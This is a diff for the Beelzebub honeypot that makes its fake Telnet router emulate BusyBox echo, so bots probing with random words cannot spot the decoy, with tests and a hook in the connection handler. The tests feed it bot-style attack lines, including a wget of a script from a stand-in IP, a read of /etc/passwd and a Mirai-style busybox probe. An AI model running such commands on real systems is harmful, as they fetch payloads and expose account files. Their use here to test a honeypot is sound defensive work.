@@ -1,0 +1,507 @@
+ATLAS//ICE: the fake router echoes any word, like a real shell
+
+Bots check a Telnet shell by sending "echo <word>" with a word of their own
+(SX_9PING, QZ7X, IOTBOT_OK...) and waiting to read it back. Configured replies
+are fixed text, so the router could only answer words listed in advance and
+gave the rest an empty line, which told the bot it had found a honeypot.
+
+shellReply (echo.go) now runs echo itself, as BusyBox would: any word, quotes,
+$SHELL-style variables, -n, -e escapes (\xHH, \0NNN, \c), redirection to a
+file, and chains joined by ";" or "&&", where every other part gets its
+configured reply. Lines without an echo, or with pipes, command substitution
+or background jobs, go to the configured rules exactly as before. Output is
+capped at 1 KiB.
+
+diff --git a/internal/protocols/strategies/TELNET/echo.go b/internal/protocols/strategies/TELNET/echo.go
+new file mode 100644
+index 0000000..d03cb8c
+--- /dev/null
++++ b/internal/protocols/strategies/TELNET/echo.go
+@@ -0,0 +1,314 @@
++package TELNET
++
++import (
++	"strconv"
++	"strings"
++
++	"github.com/beelzebub-labs/beelzebub/v3/internal/parser"
++)
++
++// ATLAS//ICE: bots check that a shell is real by sending "echo <word>" with a
++// word of their own and waiting to read it back. The configured replies are
++// fixed text, so they can only answer the words listed in advance. shellReply
++// runs echo itself, like the BusyBox shell of a real router: any word, with
++// quotes, -n and -e escapes, and inside chains such as "echo OK; uname -m",
++// where every other part gets its configured reply.
++
++// maxEchoOut caps what one command line can make the decoy send back.
++const maxEchoOut = 1024
++
++// the variables a bot may print, as a BusyBox router would have them
++var echoVars = map[string]string{
++	"SHELL": "/bin/sh",
++	"HOME":  "/root",
++	"USER":  "root",
++	"PATH":  "/bin:/sbin:/usr/bin:/usr/sbin",
++	"PWD":   "/root",
++	"?":     "0",
++	"$":     "2491",
++}
++
++type shellPart struct {
++	raw      string   // the part as typed, for the configured rules
++	words    []string // after quotes and variables
++	redirect bool     // its output goes to a file
++}
++
++// shellReply answers a line that runs echo. ok is false when the line has no
++// echo, or uses something this little shell does not follow (pipes, command
++// substitution, background jobs, an unclosed quote): the configured rules
++// then answer the whole line, as they did before.
++func shellReply(line string, rules []parser.Command) (string, bool) {
++	parts, ok := splitShell(line)
++	if !ok {
++		return "", false
++	}
++	hasEcho := false
++	for _, p := range parts {
++		if len(p.words) > 0 && p.words[0] == "echo" {
++			hasEcho = true
++		}
++	}
++	if !hasEcho {
++		return "", false
++	}
++	var out strings.Builder
++	for _, p := range parts {
++		if len(p.words) == 0 {
++			continue
++		}
++		if p.words[0] == "echo" {
++			s := runEcho(p.words[1:])
++			if !p.redirect {
++				out.WriteString(s)
++			}
++		} else {
++			matched, text := false, ""
++			for _, r := range rules {
++				if r.Regex != nil && r.Regex.MatchString(p.raw) {
++					if r.Plugin != "" {
++						return "", false
++					}
++					matched, text = true, r.Handler
++					break
++				}
++			}
++			if !matched {
++				text = "command not found"
++			}
++			if text != "" {
++				out.WriteString(text + "\n")
++			}
++		}
++		if out.Len() > maxEchoOut {
++			break
++		}
++	}
++	s := strings.TrimSuffix(out.String(), "\n")
++	if len(s) > maxEchoOut {
++		s = s[:maxEchoOut]
++	}
++	return s, true
++}
++
++// splitShell cuts a line at ";" and "&&" outside quotes, and turns each part
++// into words the way sh would.
++func splitShell(line string) ([]shellPart, bool) {
++	if strings.TrimSpace(line) == "" {
++		return nil, false
++	}
++	var (
++		parts         []shellPart
++		cur           shellPart
++		word          strings.Builder
++		inWord        bool
++		start         int
++		single, dbl   bool
++		afterRedirect bool
++	)
++	endWord := func() {
++		if inWord && !afterRedirect {
++			cur.words = append(cur.words, word.String())
++		}
++		word.Reset()
++		inWord = false
++	}
++	endPart := func(end int) {
++		endWord()
++		cur.raw = strings.TrimSpace(line[start:end])
++		parts = append(parts, cur)
++		cur = shellPart{}
++		afterRedirect = false
++	}
++	for i := 0; i < len(line); i++ {
++		c := line[i]
++		switch {
++		case single:
++			if c == '\'' {
++				single = false
++			} else {
++				word.WriteByte(c)
++			}
++		case c == '`':
++			return nil, false
++		case c == '$' && !single:
++			if i+1 < len(line) && line[i+1] == '(' {
++				return nil, false
++			}
++			name, n := varName(line[i+1:])
++			if n == 0 {
++				word.WriteByte('$')
++			} else {
++				word.WriteString(echoVars[name])
++				i += n
++			}
++			inWord = true
++		case dbl:
++			if c == '"' {
++				dbl = false
++			} else if c == '\\' && i+1 < len(line) && strings.IndexByte("$`\"\\", line[i+1]) >= 0 {
++				i++
++				word.WriteByte(line[i])
++			} else {
++				word.WriteByte(c)
++			}
++		case c == '\'':
++			single, inWord = true, true
++		case c == '"':
++			dbl, inWord = true, true
++		case c == '\\':
++			if i+1 < len(line) {
++				i++
++				word.WriteByte(line[i])
++				inWord = true
++			}
++		case c == ' ' || c == '\t':
++			endWord()
++		case c == ';':
++			endPart(i)
++			start = i + 1
++		case c == '&':
++			if i > 0 && line[i-1] == '>' {
++				continue // 2>&1
++			}
++			if i+1 < len(line) && line[i+1] == '&' {
++				endPart(i)
++				i++
++				start = i + 1
++				continue
++			}
++			return nil, false
++		case c == '|':
++			return nil, false
++		case c == '>' || c == '<':
++			endWord()
++			cur.redirect = true
++			afterRedirect = true
++		default:
++			word.WriteByte(c)
++			inWord = true
++		}
++	}
++	if single || dbl {
++		return nil, false
++	}
++	endPart(len(line))
++	return parts, true
++}
++
++// varName reads "NAME", "{NAME}", "?" or "$" after a dollar sign and says how
++// many bytes it took.
++func varName(s string) (string, int) {
++	if s == "" {
++		return "", 0
++	}
++	if s[0] == '?' || s[0] == '$' {
++		return s[:1], 1
++	}
++	if s[0] == '{' {
++		if end := strings.IndexByte(s, '}'); end > 1 {
++			return s[1:end], end + 1
++		}
++		return "", 0
++	}
++	n := 0
++	for n < len(s) && (s[n] == '_' || s[n] >= 'A' && s[n] <= 'Z' || s[n] >= 'a' && s[n] <= 'z' || n > 0 && s[n] >= '0' && s[n] <= '9') {
++		n++
++	}
++	return s[:n], n
++}
++
++// runEcho is BusyBox echo: leading -n, -e and -E, words joined by a space.
++func runEcho(args []string) string {
++	newline, escapes := true, false
++	for len(args) > 0 && len(args[0]) > 1 && args[0][0] == '-' && strings.Trim(args[0][1:], "neE") == "" {
++		for _, f := range args[0][1:] {
++			switch f {
++			case 'n':
++				newline = false
++			case 'e':
++				escapes = true
++			case 'E':
++				escapes = false
++			}
++		}
++		args = args[1:]
++	}
++	s := strings.Join(args, " ")
++	if escapes {
++		var stop bool
++		s, stop = unescape(s)
++		if stop {
++			newline = false
++		}
++	}
++	if newline {
++		s += "\n"
++	}
++	return s
++}
++
++// unescape reads echo -e escapes; stop is true at "\c", which ends the output.
++func unescape(s string) (string, bool) {
++	var b strings.Builder
++	for i := 0; i < len(s); i++ {
++		if s[i] != '\\' || i+1 == len(s) {
++			b.WriteByte(s[i])
++			continue
++		}
++		i++
++		switch c := s[i]; c {
++		case 'n':
++			b.WriteByte('\n')
++		case 't':
++			b.WriteByte('\t')
++		case 'r':
++			b.WriteByte('\r')
++		case 'a':
++			b.WriteByte('\a')
++		case 'b':
++			b.WriteByte('\b')
++		case 'f':
++			b.WriteByte('\f')
++		case 'v':
++			b.WriteByte('\v')
++		case 'e':
++			b.WriteByte(0x1b)
++		case '\\':
++			b.WriteByte('\\')
++		case 'c':
++			return b.String(), true
++		case 'x':
++			n := 0
++			for n < 2 && i+1+n < len(s) && isHex(s[i+1+n]) {
++				n++
++			}
++			if n == 0 {
++				b.WriteString("\\x")
++				continue
++			}
++			v, _ := strconv.ParseUint(s[i+1:i+1+n], 16, 8)
++			b.WriteByte(byte(v))
++			i += n
++		case '0':
++			n := 0
++			for n < 3 && i+1+n < len(s) && s[i+1+n] >= '0' && s[i+1+n] <= '7' {
++				n++
++			}
++			v, _ := strconv.ParseUint("0"+s[i+1:i+1+n], 8, 16)
++			b.WriteByte(byte(v))
++			i += n
++		default:
++			b.WriteByte('\\')
++			b.WriteByte(c)
++		}
++		if b.Len() > maxEchoOut {
++			break
++		}
++	}
++	return b.String(), false
++}
++
++func isHex(c byte) bool {
++	return c >= '0' && c <= '9' || c >= 'a' && c <= 'f' || c >= 'A' && c <= 'F'
++}
+diff --git a/internal/protocols/strategies/TELNET/echo_test.go b/internal/protocols/strategies/TELNET/echo_test.go
+new file mode 100644
+index 0000000..8615ae3
+--- /dev/null
++++ b/internal/protocols/strategies/TELNET/echo_test.go
+@@ -0,0 +1,128 @@
++package TELNET
++
++import (
++	"net"
++	"regexp"
++	"strings"
++	"testing"
++	"time"
++
++	"github.com/beelzebub-labs/beelzebub/v3/internal/parser"
++	"github.com/beelzebub-labs/beelzebub/v3/internal/tracer"
++	"github.com/stretchr/testify/assert"
++)
++
++// the rules of a small fake router, in the order Beelzebub tries them
++func routerRules() []parser.Command {
++	return []parser.Command{
++		{Regex: regexp.MustCompile(`^(enable|shell|sh)$`), Handler: ""},
++		{Regex: regexp.MustCompile(`^(cat /proc/cpuinfo|uname -m)$`), Handler: "mips"},
++		{Regex: regexp.MustCompile(`^/bin/busybox( \S+)?$`), Handler: "applet not found"},
++		{Regex: regexp.MustCompile(`^(.+)$`), Handler: "sh: not found"},
++	}
++}
++
++func TestShellReplyEchoesAnyWord(t *testing.T) {
++	for in, want := range map[string]string{
++		"echo SX_9PING":         "SX_9PING",
++		"echo QZ7X":             "QZ7X",
++		"echo 'SHELL_TEST'":     "SHELL_TEST",
++		`echo "two  words"`:     "two  words",
++		"echo   a   b":          "a b",
++		"echo -e '\\x41\\x4b'":  "AK",
++		"echo -e 'a\\tb\\nc'":   "a\tb\nc",
++		"echo -e '\\0101'":      "A",
++		"echo '\\x41'":          "\\x41",
++		"echo -n ok":            "ok",
++		"echo":                  "",
++		"echo $SHELL":           "/bin/sh",
++		"echo ${HOME}":          "/root",
++		"echo $NOPE":            "",
++		"echo hi > /tmp/.x":     "",
++		"echo -e \"\\x45CCHI\"": "ECCHI",
++	} {
++		got, ok := shellReply(in, routerRules())
++		assert.True(t, ok, in)
++		assert.Equal(t, want, got, in)
++	}
++}
++
++func TestShellReplyRunsEachPartOfAChain(t *testing.T) {
++	for in, want := range map[string]string{
++		"echo IOTBOT_OK; uname -m":      "IOTBOT_OK\nmips",
++		"echo IOTBOT_OK;uname -m":       "IOTBOT_OK\nmips",
++		"enable && echo READY":          "READY",
++		"/bin/busybox MIRAI; echo DONE": "applet not found\nDONE",
++		"echo a; frobnicate; echo b":    "a\nsh: not found\nb",
++		"echo 'semi;colon' ; echo x":    "semi;colon\nx",
++		"echo -n A; echo B":             "AB",
++	} {
++		got, ok := shellReply(in, routerRules())
++		assert.True(t, ok, in)
++		assert.Equal(t, want, got, in)
++	}
++}
++
++// lines without an echo, or ones the little shell cannot follow, stay with the
++// configured rules exactly as before
++func TestShellReplyLeavesOtherLinesToTheRules(t *testing.T) {
++	for _, in := range []string{
++		"uname -m",
++		"cd /tmp; wget http://198.51.100.7/x.sh",
++		"echo $(id)",
++		"echo `id`",
++		"cat /etc/passwd | echo x",
++		"echo 'unclosed",
++		"",
++	} {
++		_, ok := shellReply(in, routerRules())
++		assert.False(t, ok, in)
++	}
++}
++
++func TestShellReplyBoundsTheOutput(t *testing.T) {
++	got, ok := shellReply("echo "+strings.Repeat("A", 5000), routerRules())
++	assert.True(t, ok)
++	assert.LessOrEqual(t, len(got), maxEchoOut)
++	got, ok = shellReply("echo -e '"+strings.Repeat("\\x41", 2000)+"'", routerRules())
++	assert.True(t, ok)
++	assert.LessOrEqual(t, len(got), maxEchoOut)
++}
++
++func TestHandleTelnetConnection_EchoesUnknownWord(t *testing.T) {
++	client, server := net.Pipe()
++	mt := &mockTracer{}
++	servConf := parser.BeelzebubServiceConfiguration{
++		Description: "test", DeadlineTimeoutSeconds: 10, PasswordRegex: ".*", ServerName: "router",
++		Commands: routerRules(),
++	}
++	done := make(chan struct{})
++	go func() {
++		defer close(done)
++		handleTelnetConnection(server, servConf, mt, newTelnetStrategy())
++	}()
++	doTelnetAuth(client, "root", "root")
++	drain(client, 300*time.Millisecond)
++
++	client.Write([]byte("echo SX_9PING\n"))
++	buf := make([]byte, 512)
++	client.SetReadDeadline(time.Now().Add(2 * time.Second))
++	n, _ := client.Read(buf)
++	assert.True(t, strings.HasPrefix(string(buf[:n]), "SX_9PING\r\n"), "%q", buf[:n])
++	client.Close()
++	select {
++	case <-done:
++	case <-time.After(5 * time.Second):
++		t.Fatal("timeout")
++	}
++
++	found := false
++	for _, e := range mt.events {
++		if e.Status == tracer.Interaction.String() && e.Command == "echo SX_9PING" {
++			found = true
++			assert.Equal(t, "SX_9PING", e.CommandOutput)
++			assert.Equal(t, "echo", e.Handler)
++		}
++	}
++	assert.True(t, found, "expected the echo to be traced")
++}
+diff --git a/internal/protocols/strategies/TELNET/telnet.go b/internal/protocols/strategies/TELNET/telnet.go
+index df72e53..d55c4a4 100644
+--- a/internal/protocols/strategies/TELNET/telnet.go
++++ b/internal/protocols/strategies/TELNET/telnet.go
+@@ -189,6 +189,34 @@ func handleTelnetConnection(conn net.Conn, servConf parser.BeelzebubServiceConfi
+ 			break
+ 		}
+ 
++		// ATLAS//ICE: echo answers any word, as a real shell would (echo.go)
++		if out, ok := shellReply(commandInput, servConf.Commands); ok {
++			entries := []plugins.Message{
++				{Role: plugins.USER.String(), Content: commandInput},
++				{Role: plugins.ASSISTANT.String(), Content: out},
++			}
++			telnetStrategy.Sessions.Append(sessionKey, entries...)
++			histories = append(histories, entries...)
++			if _, err := conn.Write([]byte(strings.ReplaceAll(out, "\n", "\r\n") + "\r\n")); err != nil {
++				break
++			}
++			tr.TraceEvent(tracer.Event{
++				Msg:           "TELNET Terminal Session Interaction",
++				RemoteAddr:    conn.RemoteAddr().String(),
++				SourceIp:      host,
++				SourcePort:    port,
++				Status:        tracer.Interaction.String(),
++				Command:       commandInput,
++				CommandOutput: out,
++				ID:            uuidSession.String(),
++				Protocol:      tracer.TELNET.String(),
++				User:          username,
++				Description:   servConf.Description,
++				Handler:       "echo",
++			})
++			continue
++		}
++
+ 		// Match command against regexes
+ 		matched := false
+ 		for _, command := range servConf.Commands {
